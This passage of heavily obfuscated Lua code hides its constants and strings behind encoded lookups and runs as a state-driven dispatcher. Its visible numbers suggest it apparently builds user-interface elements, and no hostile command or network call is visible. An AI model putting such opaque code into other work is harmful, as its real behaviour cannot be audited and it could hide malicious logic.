js=Y[x[2]]ms,ys=p(-17897),p(-18039)ys=js[ys]Ss=S(o(ys,G,js,ms))ys,js,ms=nil,nil,nil T=S(b(Ss))Ss=nil m=nil end end else if 13244661>m then bs=C[39]ys=G[bs]bs=nil n=C[4]v=G[n]n=nil bs=o(ys,G,v)ys,v=nil,nil ys=C[129]ms=bs==ys ys,bs=nil,nil m,Ss=ms and 2991420 or 15543328,ms ms=nil elseif m<13259352.5 then us=C[91]e=G[us]us=nil us=o(e,G)e=nil D=us us=nil m=4021998 elseif 13282316>m then gs=Y[x[1]]js=not gs gs=nil m=js and 1151855 or 11365540 js=nil else us={}e=us us=nil m=11725944 end end else if m>13587457.5 then if m<13607869 then m=v v=nil ms=bs bs=nil m=3524465 elseif 13647984>m then m=ys ys=nil ys=C[106]Hs=ms and ys Ss,ms,ys=nil,nil,nil Ss=C[60]gs=Hs or Ss Hs,Ss=nil,nil ys,n,Ss=m,C[106],m v=Y[x[2]]bs=v==n n,v=nil,nil v=p(-17870)ms=bs and v ys,bs,v=nil,nil,nil ys=C[60]Hs=ms or ys Ss,ms,ys=nil,nil,nil ys,v=C[73],C[17]bs=Hs..v v=nil ms=ys..bs bs,ys=nil,nil Ss=gs..ms ms=nil ms=q()Y[ms]=Ss Ss=nil Ss=Y[x[5]]ys=o(Ss,G)Ss=nil Ss=q()Y[Ss]=ys ys=nil v=C[35]bs=G[v]v=nil v=C[126]ys=bs[v]bs,v=nil,nil v=d(7130782,{x[6];Ss,x[7];x[2];ms},G)bs=o(ys,G,v)ys,bs,v=nil,nil,nil ys=Y[x[8]]v=Y[x[9]]Xs=C[45]c=G[Xs]Xs=nil Xs=C[80]n=c[Xs]c,Xs=nil,nil Xs,M=.5,C[119]hs=G[M]M=nil M=C[101]f=hs[M]hs,M=nil,nil hs=C[5]i=f[hs]f,hs=nil,nil Ys=C[119]M=G[Ys]Ys=nil Ys=C[63]hs=M[Ys]M,Ys=nil,nil M=p(-17935)f=hs[M]hs,M=nil,nil c=o(n,G,Xs,i,f)n,Xs,i,f=nil,nil,nil,nil hs,Xs=C[62],C[113]f=G[hs]hs=nil hs=C[80]i=f[hs]f,hs=nil,nil ds,hs,M,Ys=0,0,520,0 f=o(i,G,hs,M,Ys,ds)i,hs,M,Ys,ds=nil,nil,nil,nil,nil n={[Xs]=f}f,Xs=nil,nil bs=C[97]bs=ys[bs]bs=o(bs,G,ys,v,c,n)ys,v,c,n=nil,nil,nil,nil ys=Y[x[8]]i=C[45]n=Y[x[10]]Xs=G[i]i=nil i=C[80]c=Xs[i]Xs,i=nil,nil i=.5 Xs=o(c,G,i)c,i=nil,nil f,i=1,C[76]c={[i]=f}f,i=nil,nil v=C[97]v=ys[v]v=o(v,G,ys,n,Xs,c)ys,n,Xs,c=nil,nil,nil,nil ys=C[131]ys=v[ys]ys=o(ys,G,v)ys,v=nil,nil ys=C[131]ys=bs[ys]ys=o(ys,G,bs)ys=nil v=p(-17991)ys=bs[v]v=nil v=p(-18015)v=ys[v]n=Q(9213885,{x[11],x[12],x[13],x[14]},G)v=o(v,G,ys,n)v,ys,n=nil,nil,nil js=nil js=nil gs=nil gs=nil Hs=nil Hs=nil ms=O(ms)ms=nil Ss=O(Ss)Ss=nil bs=nil bs=nil m=nil T=S()elseif m<13682278.5 then U={}As=U U=nil m=758857 else V,E=P,C[110]A=G[E]E=nil E=C[102]Rs=A[E]A,E=nil,nil as,H=C[55],C[26]E={[H]=V;[as]=qs}H,as=nil,nil A=o(Rs,G,As,E)Rs,A,E=nil,nil,nil V=nil V=nil qs=nil qs=nil m=12295302 end else if 13331173.5>m then js=Z[1]gs=js Y[x[1]]=gs gs=nil Hs=C[22]gs=G[Hs]Hs=nil ys=Y[x[2]]bs={o(gs,G,ys)}Ss,Hs,ms=bs[2],bs[1],bs[3]bs,gs,ys=nil,nil,nil m=8160717 elseif 13456864>m then Xs=C[23]c=G[Xs]Xs=nil Xs=C[14]n=c[Xs]c,Xs=nil,nil bs=n n=nil m=4312225 elseif m<13570845 then m=gs and 13753531 or 918669 gs=nil else m=gs and 79911 or 1113789 gs=nil end end end else if m<14319882 then if m>13927238.5 then if m<13934160 then m=Hs Hs=nil m,js=gs and 7819748 or 16443361,gs gs=nil elseif m<13974037.5 then c=p(-17865)n=Hs[c]c=nil c=p(-18052)c=n[c]c=o(c,G,n)n=nil v=c c=nil m=7813869 elseif 14157089.5>m then gs=C[48]js=G[gs]gs=nil Hs=Y[x[1]]gs=S(o(js,G,Hs))js,Hs=nil,nil T=S(b(gs))gs=nil m=nil else c,v=C[81],m n=G[c]c=nil bs,m=n,n and 13596135 or 5668084 n=nil end else if m>13787097.5 then if 13862683.5>m then D=q()Y[D]=K K=nil K=Y[D]R,Zs=C[47],C[47]X=Y[D]us=X[Zs]X,Zs=nil,nil e,m=us,us and 11725944 or 13299111 us=nil else n=#Ss c=0 v=n>c c,n=nil,nil ys=v v=nil m=11876820 end else if m<13739741.5 then n=nil n=nil c=nil c=nil m=713498 elseif m<13764537.5 then Ss=16103377~=6502409 gs=Y[x[2]]Hs=C[58]gs[Hs]=Ss gs,Hs,Ss=nil,nil,nil m=918669 else Xs,hs=m,C[39]f=G[hs]hs=nil Ys=C[53]M=bs[Ys]Ys=nil hs=o(f,G,M)f,M=nil,nil f=C[75]i=hs==f f,hs=nil,nil m,c=i and 9385974 or 11713152,i i=nil end end end else if m<14539435.5 then if m<14359285.5 then m=v and 3972865 or 13725952 v=nil elseif 14406972.5>m then gs=Y[x[1]]Hs=C[67]js=gs[Hs]gs,Hs=nil,nil gs=not js m=gs and 4586445 or 14791419 gs=nil elseif m<14461266 then m=Ys Ys=nil Xs=M M=nil m=12185252 else Ss=C[110]Hs=G[Ss]Ss=nil Ss=C[102]gs=Hs[Ss]Hs,Ss=nil,nil ys=C[47]ms=Y[x[1]]Ss=ms[ys]ms,ys=nil,nil Hs=o(gs,G,Ss,js)gs,Hs,Ss=nil,nil,nil m=15364789 end else if 14604736>m then Hs=Y[x[2]]gs=Hs Hs=nil m=6426870 elseif 14685643.5>m then ms=C[118]Ss=G[ms]ms=nil js=Ss Ss=nil m=13236138 elseif 14769024>m then js=720157<12838900 m=js and 12525609 or 16148011 js=nil else Hs=C[44]gs=js[Hs]Hs=nil ys=C[88]ms=gs[ys]ys=nil ys=0 Ss=ms<=ys ys,ms=nil,nil Hs,m=Ss,Ss and 15821477 or 10094264 Ss=nil end end end end else if m>16016183.5 then if 16346669.5>m then if m<16159039 then if m<16089202.5 then if 16055124>m then m=i i=nil n=Xs Xs=nil m=4871385 elseif 16073324>m then gs=q()Y[gs]=js js=nil js=Y[gs]m=js and 12052478 or 15684608 js=nil else n,ys=C[39],m v=G[n]n=nil n=o(v,G,Ss)v=nil v=C[75]bs=n==v v,n=nil,nil ms,m=bs,bs and 2550464 or 12661851 bs=nil end else if m<16119083 then js,ms=Z[1],C[39]Ss=G[ms]ms=nil ms=o(Ss,G,js)Ss=nil Ss=C[75]Hs=ms==Ss Ss,ms=nil,nil m,gs=Hs and 11653259 or 6243357,Hs Hs=nil else m=nil T=S()end end else if 16178191.5>m then m=Hs Hs=nil m,js=gs and 16058398 or 3015417,gs gs=nil elseif m<16192478 then ms=nil ms=nil m=1113789 elseif m<16224309 then m=Ss Ss=nil m,gs=Hs and 6426870 or 14584814,Hs Hs=nil else v=C[23]bs=G[v]v=nil v=C[14]ys=bs[v]bs,v=nil,nil Ss=ys ys=nil m=2424516 end end else if 16673193>m then if m<16513992 then Hs=C[118]gs=G[Hs]Hs=nil js=gs gs=nil m=7819748 elseif m<16590395 then ms=C[71]js=Y[x[1]]Ss=G[ms]ms=nil ms=p(-17862)Hs=Ss[ms]Ss,ms=nil,nil Ss=p(-18040)Ss=js[Ss]gs=S(o(Ss,G,js,Hs))Ss,js,Hs=nil,nil,nil T=S(b(gs))gs=nil m=nil elseif 16630748.5>m then qs=Y[I]Rs=p(-17924)W=qs[Rs]qs,Rs=nil,nil qs=C[8]qs=W[qs]Rs=L(2823292,{P},G)qs=o(qs,G,W,Rs)qs,W,Rs=nil,nil,nil Rs=C[120]qs=G[Rs]Rs=nil Rs=C[80]W=qs[Rs]qs,Rs=nil,nil Rs=C[122]qs=o(W,G,Rs)W,Rs=nil,nil H,Rs,W=C[51],C[103],qs E=G[H]H=nil H=C[80]A=E[H]E,H=nil,nil as,H=15,0 E=o(A,G,H,as)A,H,as=nil,nil,nil W[Rs]=E W,Rs,E=nil,nil,nil A=Y[V]Rs,W=C[38],qs W[Rs]=A W,Rs,A=nil,nil,nil A=C[120]Rs=G[A]A=nil A=C[80]W=Rs[A]Rs,A=nil,nil A=C[70]Rs=o(W,G,A)W,A=nil,nil A,W,as=C[69],Rs,C[12]H=G[as]as=nil as=C[124]E=H[as]H,as=nil,nil t,Cs,as=40,180,100 H=o(E,G,as,t,Cs)E,as,t,Cs=nil,nil,nil,nil W[A]=H W,A,H=nil,nil,nil A,W,E=C[56],Rs,1 W[A]=E W,A,E=nil,nil,nil A,W,E=p(-17887),Rs,.5 W[A]=E W,A,E=nil,nil,nil W,A=Rs,C[38]E=Y[V]W[A]=E W,A,E=nil,nil,nil E=C[120]A=G[E]E=nil E=C[80]W=A[E]A,E=nil,nil E=C[82]A=o(W,G,E)W,E=nil,nil E,W,H=C[26],A,p(-18026)W[E]=H W,E,H=nil,nil,nil W,H,E=A,p(-17914),C[133]W[E]=H W,E,H=nil,nil,nil E,W,t=C[42],A,C[62]as=G[t]t=nil t=C[80]H=as[t]as,t=nil,nil t,l,Cs,a=0,22,0,0 as=o(H,G,t,Cs,a,l)H,t,Cs,a,l=nil,nil,nil,nil,nil W[E]=as W,E,as=nil,nil,nil E,W,t=C[113],A,C[62]as=G[t]t=nil t=C[80]H=as[t]as,t=nil,nil a,t,l,Cs=0,1,45,0 as=o(H,G,t,Cs,a,l)H,t,Cs,a,l=nil,nil,nil,nil,nil W[E]=as W,E,as=nil,nil,nil W,H,E=A,1,C[76]W[E]=H W,E,H=nil,nil,nil W,Cs=A,C[119]t=G[Cs]E=C[57]Cs=nil Cs=C[57]as=t[Cs]t,Cs=nil,nil t=C[112]H=as[t]as,t=nil,nil W[E]=H W,E,H=nil,nil,nil E,W,H=C[89],A,40 W[E]=H W,E,H=nil,nil,nil W,H,E=A,13241786~=7866870,p(-17872)W[E]=H W,E,H=nil,nil,nil W,E=A,C[38]H=Y[V]W[E]=H W,E,H=nil,nil,nil W={}E=q()Y[E]=W W=nil H=q()W=nil Y[H]=W W=nil as=q()W=14827088<4100604 Y[as]=W W=nil W=r(3241402,{V},G)Cs,l=C[106],p(-17878)t=Y[E]k=C[62]g=G[k]k=nil k=C[80]Ps=g[k]g,k=nil,nil k,os,w,s=0,0,85,35 g=o(Ps,G,k,s,os,w)Ps,k,s,os,w=nil,nil,nil,nil,nil k,Ps=p(-17980),p(-18043)a=o(W,G,l,g,Ps,k)l,g,Ps,k=nil,nil,nil,nil t[Cs]=a t,Cs,a=nil,nil,nil Cs,l,k=C[60],p(-17934),C[62]t=Y[E]g=G[k]k=nil k=C[80]Ps=g[k]g,k=nil,nil s,w,os,k=275,85,0,0 g=o(Ps,G,k,s,os,w)Ps,k,s,os,w=nil,nil,nil,nil,nil k,w=p(-17860),C[62]os=G[w]Ps=p(-17964)w=nil w=C[80]s=os[w]os,w=nil,nil D,R,w,K=0,130,0,130 os=o(s,G,w,K,D,R)s,w,K,D,R=nil,nil,nil,nil,nil K=C[62]w=G[K]K=nil K=C[80]s=w[K]w,K=nil,nil e,K,R,D=0,.5,.42,0 w=S(o(s,G,K,D,R,e))s,K,D,R,e=nil,nil,nil,nil,nil a=o(W,G,l,g,Ps,k,os,b(w))l,g,Ps,k,os,w=nil,nil,nil,nil,nil,nil t[Cs]=a t,Cs,a=nil,nil,nil a=C[120]Cs=G[a]a=nil a=C[80]t=Cs[a]Cs,a=nil,nil a=C[130]Cs=o(t,G,a)t,a=nil,nil t=q()Y[t]=Cs Cs=nil l=p(-17886)Cs=Y[t]a=C[26]Cs[a]=l Cs,a,l=nil,nil,nil a=C[64]Cs=Y[t]g=C[25]Ps=G[g]g=nil g=C[80]l=Ps[g]Ps,g=nil,nil k,g=0,.5 Ps=o(l,G,g,k)l,g,k=nil,nil,nil Cs[a]=Ps Cs,a,Ps=nil,nil,nil Cs=Y[t]g,a=C[62],C[42]Ps=G[g]g=nil g=C[80]l=Ps[g]Ps,g=nil,nil g,os,s,k=.5,315,0,0 Ps=o(l,G,g,k,s,os)l,g,k,s,os=nil,nil,nil,nil,nil Cs[a]=Ps Cs,a,Ps=nil,nil,nil g,a=C[62],C[113]Cs=Y[t]Ps=G[g]g=nil g=C[80]l=Ps[g]Ps,g=nil,nil g,k,s,os=0,230,0,46 Ps=o(l,G,g,k,s,os)l,g,k,s,os=nil,nil,nil,nil,nil Cs[a]=Ps Cs,a,Ps=nil,nil,nil a,g=C[33],C[12]Cs=Y[t]Ps=G[g]g=nil g=C[124]l=Ps[g]Ps,g=nil,nil g,s,k=150,255,50 Ps=o(l,G,g,k,s)l,g,k,s=nil,nil,nil,nil Cs[a]=Ps Cs,a,Ps=nil,nil,nil Cs=Y[t]l,a=p(-18023),C[133]Cs[a]=l Cs,a,l=nil,nil,nil Cs=Y[t]a,g=C[50],C[12]Ps=G[g]g=nil g=C[124]l=Ps[g]Ps,g=nil,nil g,s,k=255,255,255 Ps=o(l,G,g,k,s)l,g,k,s=nil,nil,nil,nil Cs[a]=Ps Cs,a,Ps=nil,nil,nil Cs=Y[t]a,k=C[57],C[119]g=G[k]k=nil k=C[57]Ps=g[k]g,k=nil,nil g=C[112]l=Ps[g]Ps,g=nil,nil Cs[a]=l Cs,a,l=nil,nil,nil a,l=C[89],20 Cs=Y[t]Cs[a]=l Cs,a,l=nil,nil,nil Cs=Y[t]l,a=4416760<9293557,C[123]Cs[a]=l Cs,a,l=nil,nil,nil Cs=Y[t]a=C[38]l=Y[V]Cs[a]=l Cs,a,l=nil,nil,nil l=C[120]a=G[l]l=nil l=C[80]Cs=a[l]a,l=nil,nil l=C[122]a=o(Cs,G,l)Cs,l=nil,nil l,Cs,k=C[103],a,C[51]g=G[k]k=nil k=C[80]Ps=g[k]g,k=nil,nil k,s=0,12 g=o(Ps,G,k,s)Ps,k,s=nil,nil,nil Cs[l]=g Cs,l,g=nil,nil,nil Ps=Y[t]l,Cs=C[38],a Cs[l]=Ps Cs,l,Ps=nil,nil,nil Ps=C[45]l=G[Ps]Ps=nil Ps=C[80]Cs=l[Ps]l,Ps=nil,nil os,Ps=C[119],.2 s=G[os]os=nil os=C[101]k=s[os]s,os=nil,nil s=p(-17893)g=k[s]k,s=nil,nil w=C[119]os=G[w]w=nil w=C[63]s=os[w]os,w=nil,nil os=C[86]k=s[os]s,os=nil,nil l=o(Cs,G,Ps,g,k)Cs,Ps,g,k=nil,nil,nil,nil Cs=q()Y[Cs]=l l=nil Ps=Q(13311529,{H,E;gs;Cs},G)l=q()Y[l]=Ps Ps=nil s=C[105]k=Y[Ss]g=k[s]k,s=nil,nil Ps,m=g,g and 4545281 or 82246 g=nil else gs=Y[x[1]]Ss,Hs=p(-17910),C[104]Hs=gs[Hs]Hs=o(Hs,G,gs,Ss)gs,Ss=nil,nil js,m=Hs,Hs and 10938886 or 3412726 Hs=nil end else if m<16687418.5 then hs,i=C[36],m f=G[hs]hs=nil Xs,m=f,f and 9344527 or 16051850 f=nil elseif 16704321.5>m then m=qs qs=nil U,m=P,P and 8052063 or 988858 P=nil elseif 16743434.5>m then ys,v=m,C[109]bs=G[v]v=nil c=C[98]n=js[c]c=nil v=o(bs,G,n)bs,n=nil,nil bs=0 ms=v or bs ys,v,bs=nil,nil,nil ys=1 Ss=ms+ys ys,ms=nil,nil Y[gs]=Ss Ss=nil m=14869488 else Ss=C[13]js=Y[x[1]]ms=Y[x[2]]ys,bs=C[15],p(-17939)Hs={[Ss]=ms;[ys]=bs}ms,Ss,bs,ys=nil,nil,nil,nil gs=S(o(js,G,Hs))js,Hs=nil,nil T=S(b(gs))gs=nil m=nil end end end else if m<15362184.5 then if 14955060.5>m then if m>14871275.5 then if m<14908836 then gs=C[71]js=G[gs]gs=nil Hs=Y[x[1]]Ss,ms=235473<14714824,p(-17971)ms=js[ms]gs=S(o(ms,G,js,Hs,Ss))ms,js,Hs,Ss=nil,nil,nil,nil T=S(b(gs))gs=nil m=nil else ys=C[40]ms=G[ys]ys=nil ys=C[14]Ss=ms[ys]ms,ys=nil,nil gs=Ss Ss=nil m=16170067 end else if 14832332>m then js=Y[x[2]]Hs=C[106]gs=o(js,G,Hs)js,gs,Hs=nil,nil,nil m=3971964 elseif m<14851462.5 then m=Xs Xs=nil i=q()Xs=p(-17918)Y[i]=Xs Xs=nil M,f=C[85],m hs=c[M]M=nil m,Xs=hs and 8134838 or 9570304,hs hs=nil else Ss=js ys=Y[gs]ms=C[98]Ss[ms]=ys Ss,ms,ys=nil,nil,nil Ss=Y[gs]T=S(Ss)Ss=nil m=nil end end else if 15075109.5>m then P=p(-17990)W=Hs..P U=C[77]P=nil V=U..W W,U=nil,nil I=V V=nil m=7370348 elseif m<15245040 then As,I,M=3,m,C[56]ds=bs and As I,As=nil,nil I=1.5 Ys=ds or I ds,I=nil,nil i={[f]=hs;[M]=Ys}hs,f,Ys,M=nil,nil,nil,nil n=C[97]n=v[n]n=o(n,G,v,c,Xs,i)v,c,Xs,i=nil,nil,nil,nil v=C[131]v=n[v]v=o(v,G,n)v,n=nil,nil Xs=C[1]v=Y[x[3]]c=ys[Xs]Xs=nil Xs=Y[x[4]]ds,M,Ys,f=m,m,bs,C[100]m=bs and 9526094 or 8728250 elseif 15332476.5>m then ys=C[96]gs=G[ys]ys=nil v=Q(16772007,{ms;js},G)n={o(gs,G,v)}bs,ys=n[2],n[1]n,gs,v=nil,nil,nil m=ys and 4426647 or 9150502 gs=ys else js,Ss=Z[1],C[46]Hs=Y[x[1]]gs=Hs[Ss]Hs,Ss=nil,nil Hs=o(gs,G,js)gs,Hs=nil,nil js=nil js=nil m=nil T=S()end end else if m>15613968 then if 15728571.5>m then gs=O(gs)gs=nil T=S()m=nil elseif 15797006>m then As=C[39]I=G[As]Ys=m As=nil U=C[48]V=G[U]U=nil As=o(I,G,V)I,V=nil,nil I=C[129]ds=As==I I,As=nil,nil M,m=ds,ds and 8459866 or 14428475 ds=nil elseif m<15900997 then m=Hs and 11726530 or 3787711 Hs=nil else m=14746629 end else if m<15398972.5 then js=nil js=nil m=nil T=S()elseif m<15466526.5 then i=C[36]Xs=G[i]i=nil i=C[14]c=Xs[i]Xs,i=nil,nil v=c c=nil m=7386462 elseif 15521612.5>m then U={}As=U U=nil m=477651 else m=Ss and 8435554 or 16714862 Ss=nil end end end end end end else if m>4485624 then if m<6817352.5 then if 5935760.5>m then if 5237286>m then if 4809266>m then if 4601088>m then if 4544941>m then m=V V=nil M[I]=As M,I,As=nil,nil,nil W,I=C[109],C[95]M=Y[f]V=m U=G[W]W=nil qs=C[95]P=ds[qs]qs=nil W=o(U,G,P)U,P=nil,nil U=0 As=W or U V,W,U=nil,nil,nil M[I]=As M,I,As=nil,nil,nil m=6208377 elseif m<4565863 then s=Y[Ss]os=C[41]k=s[os]s,os=nil,nil g=not k k=nil Ps=g g=nil m=82246 else gs=1 T=S(gs)gs=nil m=nil end else if m<4681439 then I=C[12]ds=G[I]I=nil I=C[124]Ys=ds[I]ds,I=nil,nil V,As,I=165,120,140 ds=o(Ys,G,I,As,V)Ys,I,As,V=nil,nil,nil,nil hs=ds ds=nil m=10663679 else A,P=not Rs,P+qs W=P<=U W=A and W A=P>=U A=Rs and A W=A or W A=nil A=7415634 m=W and A A,W=nil,nil W=9953320 m=m or W W=nil end end else if m<5000430.5 then m=c c=nil bs=n n=nil m=13596135 elseif m<5151689.5 then m=U U=nil I,m=V,V and 7370348 or 14965512 V=nil elseif m<5194471 then ms,gs,js=C[55],Z[2],Z[1]Ss=js[ms]ms=nil ys=C[55]ms=gs[ys]ys=nil Hs=Ss>ms ms,Ss=nil,nil T=S(Hs)Hs=nil m=nil else m=nil T=S()end end else if 5608683>m then if m<5428065 then if m<5305564 then Ss=p(-18057)js=Y[x[1]]Hs=Y[x[2]]Ss=js[Ss]gs=S(o(Ss,G,js,Hs))Ss,js,Hs=nil,nil,nil T=S(b(gs))gs=nil m=nil elseif 5362908.5>m then gs=Y[x[1]]js=not gs gs=nil m=js and 14831227 or 3971964 js=nil else ms=q()Y[ms]=gs gs=nil gs=Y[ms]m=gs and 15305373 or 2840797 gs=nil end else if m<5515595 then ds=Y[Xs]M=ds ds=nil m=4212179 else qs=C[9]P=ds[qs]qs=nil U=P P=nil m=6469452 end end else if m<5669105.5 then i=C[14]Xs=G[i]c=m i=nil m,n=Xs and 4871385 or 16681056,Xs Xs=nil elseif m<5688237 then v,n=ms,m m=ms and 6981880 or 11000929 elseif m<5802418.5 then Ys=C[62]M=G[Ys]Ys=nil Ys=C[80]hs=M[Ys]M,Ys=nil,nil I,Ys,As,ds=0,0,100,100 M=o(hs,G,Ys,ds,I,As)hs,Ys,ds,I,As=nil,nil,nil,nil,nil f=M M=nil m=1874453 else Hs=C[35]gs=G[Hs]Hs=nil Hs=p(-18021)js=gs[Hs]gs,Hs=nil,nil Hs=.1 gs=o(js,G,Hs)js,gs,Hs=nil,nil,nil m=14746629 end end end else if m<6316759.5 then if 6153809>m then if m>6050527 then if m<6082473 then ms,bs=m,C[81]ys=G[bs]bs=nil m,Ss=ys and 939098 or 1737455,ys ys=nil else ys=C[58]ms=Y[x[2]]Ss=ms[ys]ms,ys=nil,nil Hs=not Ss Ss=nil gs=Hs Hs=nil m=13562910 end else if m<5991864 then m=I I=nil m=M and 6010697 or 6208377 M=nil elseif m<6024348 then M=Y[f]Rs,W,V=C[39],m,m qs=G[Rs]I=C[128]Rs=nil E=C[128]A=ds[E]E=nil Rs=o(qs,G,A)qs,A=nil,nil qs=C[110]P=Rs==qs qs,Rs=nil,nil U,m=P,P and 3528916 or 7165826 P=nil else I=C[12]ds=G[I]I=nil I=C[124]Ys=ds[I]ds,I=nil,nil V,As,I=185,120,150 ds=o(Ys,G,I,As,V)Ys,I,As,V=nil,nil,nil,nil hs=ds ds=nil m=10378436 end end else if m<6206983.5 then m=ms ms=nil m,js=Ss and 13236138 or 14624658,Ss Ss=nil elseif m<6208308.5 then bs[i]=f bs,i,f=nil,nil,nil bs,i,M=Xs,C[64],C[25]hs=G[M]M=nil M=C[80]f=hs[M]hs,M=nil,nil Ys,M=.5,.5 hs=o(f,G,M,Ys)f,M,Ys=nil,nil,nil bs[i]=hs bs,i,hs=nil,nil,nil f,i,bs=1,C[76],Xs bs[i]=f bs,i,f=nil,nil,nil bs,f,i=Xs,Hs,p(-18050)bs[i]=f bs,i,f=nil,nil,nil M,bs=C[12],Xs hs=G[M]i=C[100]M=nil M=C[124]f=hs[M]hs,M=nil,nil Ys,ds,M=150,195,170 hs=o(f,G,M,Ys,ds)f,M,Ys,ds=nil,nil,nil,nil bs[i]=hs bs,i,hs=nil,nil,nil f,bs,i=v,Xs,C[38]bs[i]=f bs,i,f=nil,nil,nil f=C[120]i=G[f]f=nil f=C[80]bs=i[f]i,f=nil,nil f=C[82]i=o(bs,G,f)bs,f=nil,nil f=C[113]Ys=C[62]M=G[Ys]bs=i Ys=nil Ys=C[80]hs=M[Ys]M,Ys=nil,nil As,Ys,I,ds=0,1,.2,0 M=o(hs,G,Ys,ds,I,As)hs,Ys,ds,I,As=nil,nil,nil,nil,nil bs[f]=M bs,f,M=nil,nil,nil f,Ys,bs=C[42],C[62],i M=G[Ys]Ys=nil Ys=C[80]hs=M[Ys]M,Ys=nil,nil I,ds,Ys,As=.75,0,0,0 M=o(hs,G,Ys,ds,I,As)hs,Ys,ds,I,As=nil,nil,nil,nil,nil bs[f]=M bs,f,M=nil,nil,nil bs,hs,f=i,1,C[76]bs[f]=hs bs,f,hs=nil,nil,nil f,bs,hs=C[133],i,Ss bs[f]=hs bs,f,hs=nil,nil,nil f,bs,Ys=C[50],i,C[12]M=G[Ys]Ys=nil Ys=C[124]hs=M[Ys]M,Ys=nil,nil Ys,ds,I=180,150,215 M=o(hs,G,Ys,ds,I)hs,Ys,ds,I=nil,nil,nil,nil bs[f]=M bs,f,M=nil,nil,nil bs,f,ds=i,C[57],C[119]Ys=G[ds]ds=nil ds=C[57]M=Ys[ds]Ys,ds=nil,nil Ys=C[112]hs=M[Ys]M,Ys=nil,nil bs[f]=hs bs,f,hs=nil,nil,nil bs,hs,f=i,22,C[89]bs[f]=hs bs,f,hs=nil,nil,nil bs,f,hs=i,C[38],v bs[f]=hs bs,f,hs=nil,nil,nil Ys,M,f,hs=C[37],C[1],C[27],C[87]bs={[f]=v;[hs]=c;[M]=Xs,[Ys]=i}f,hs,M,Ys=nil,nil,nil,nil T=S(bs)bs=nil m=nil elseif m<6225867 then Ys=nil Ys=nil ds=nil ds=nil m=9597577 else m=gs and 14494057 or 15364789 gs=nil end end else if m<6448161 then if 6393772>m then M=q()hs=1920 Y[M]=hs hs=nil Ys=q()hs=1080 Y[Ys]=hs hs=nil ds=q()hs=1.15 Y[ds]=hs hs=nil I=B(14385470,{ms;M;Ys;ds},G)hs=q()Y[hs]=I I=nil V=C[120]As=G[V]V=nil V=C[80]I=As[V]As,V=nil,nil V=p(-17898)As=o(I,G,V)I,V=nil,nil I=q()Y[I]=As As=nil As=Y[I]U,V=Xs,C[26]As[V]=U As,V,U=nil,nil,nil U=6143130~=3142630 As=Y[I]V=p(-17936)As[V]=U As,V,U=nil,nil,nil U,V=3306473>=10956498,p(-17854)As=Y[I]As[V]=U As,V,U=nil,nil,nil U=c As=Y[I]V=C[38]As[V]=U As,V,U=nil,nil,nil U=C[120]V=G[U]U=nil U=C[80]As=V[U]V,U=nil,nil U=C[19]V=o(As,G,U)As,U=nil,nil As=q()Y[As]=V V=nil V=Y[As]U,qs=C[113],C[62]P=G[qs]qs=nil qs=C[80]W=P[qs]P,qs=nil,nil Rs,E,qs,A=0,0,1,1 P=o(W,G,qs,Rs,A,E)W,qs,Rs,A,E=nil,nil,nil,nil,nil V[U]=P V,U,P=nil,nil,nil qs=C[12]V=Y[As]U=C[33]P=G[qs]qs=nil qs=C[124]W=P[qs]P,qs=nil,nil qs,A,Rs=0,0,0 P=o(W,G,qs,Rs,A)W,qs,Rs,A=nil,nil,nil,nil V[U]=P V,U,P=nil,nil,nil U=C[76]V=Y[As]W=.5 V[U]=W V,U,W=nil,nil,nil W,U=0,C[30]V=Y[As]V[U]=W V,U,W=nil,nil,nil U=C[38]V=Y[As]W=Y[I]V[U]=W V,U,W=nil,nil,nil W=C[120]U=G[W]W=nil W=C[80]V=U[W]U,W=nil,nil W=C[19]U=o(V,G,W)V,W=nil,nil V=q()Y[V]=U U=nil W=C[113]U=Y[V]Rs=C[62]qs=G[Rs]Rs=nil Rs=C[80]P=qs[Rs]qs,Rs=nil,nil Rs,E,H,A=0,0,0,520 qs=o(P,G,Rs,A,E,H)P,Rs,A,E,H=nil,nil,nil,nil,nil U[W]=qs U,W,qs=nil,nil,nil U=Y[V]W,Rs=C[42],C[62]qs=G[Rs]Rs=nil Rs=C[80]P=qs[Rs]qs,Rs=nil,nil E,Rs,H,A=.5,.5,0,0 qs=o(P,G,Rs,A,E,H)P,Rs,A,E,H=nil,nil,nil,nil,nil U[W]=qs U,W,qs=nil,nil,nil Rs=C[25]U=Y[V]W=C[64]qs=G[Rs]Rs=nil Rs=C[80]P=qs[Rs]qs,Rs=nil,nil A,Rs=.5,.5 qs=o(P,G,Rs,A)P,Rs,A=nil,nil,nil U[W]=qs U,W,qs=nil,nil,nil U=Y[V]Rs=C[12]qs=G[Rs]W=C[33]Rs=nil Rs=C[124]P=qs[Rs]qs,Rs=nil,nil E,A,Rs=25,5,15 qs=o(P,G,Rs,A,E)P,Rs,A,E=nil,nil,nil,nil U[W]=qs U,W,qs=nil,nil,nil W,P=C[76],.05 U=Y[V]U[W]=P U,W,P=nil,nil,nil P,W=0,C[30]U=Y[V]U[W]=P U,W,P=nil,nil,nil U=Y[V]P,W=16040349>10005414,p(-17986)U[W]=P U,W,P=nil,nil,nil U=Y[V]W=C[38]P=Y[I]U[W]=P U,W,P=nil,nil,nil P=C[120]W=G[P]P=nil P=C[80]U=W[P]W,P=nil,nil P=p(-17947)W=o(U,G,P)U,P=nil,nil U=q()Y[U]=W W=nil P=C[84]W=Y[U]qs=Y[hs]Rs=o(qs,G)qs=nil W[P]=Rs W,P,Rs=nil,nil,nil P=C[38]W=Y[U]qs=Y[V]W[P]=qs W,P,qs=nil,nil,nil W=nil P=q()Y[P]=W W=nil Rs=C[67]qs=Y[ms]W=qs[Rs]qs,Rs=nil,nil m=W and 11013951 or 16596167 W=nil elseif 6402256.5>m then f=C[118]i=G[f]f=nil c=i i=nil m=14833437 elseif m<6417000.5 then js=0 gs=q()Y[gs]=js js=nil ys,Hs=C[92],p(-18038)ms=G[ys]ys=nil n=C[29]v=Y[x[1]]bs=v[n]v,n=nil,nil ys=o(ms,G,bs)ms,bs=nil,nil ms=p(-17915)Ss=ys..ms ms,ys=nil,nil js=Hs..Ss Ss,Hs=nil,nil Hs=q()Y[Hs]=js js=nil bs=C[91]ys=G[bs]ms=m bs=nil m,Ss=ys and 7134247 or 6205727,ys ys=nil else Hs,m=gs,gs and 9799859 or 10514316 end else if m<6563114.5 then m=W W=nil As,m=U,U and 4544601 or 8893695 U=nil elseif m<6705082 then ms,js=C[55],Z[1]Ss=js[ms]gs=Z[2]ms=nil ys=C[55]ms=gs[ys]ys=nil Hs=Ss>ms ms,Ss=nil,nil T=S(Hs)Hs=nil m=nil elseif 6767630.5>m then m,Ss=879620,ys 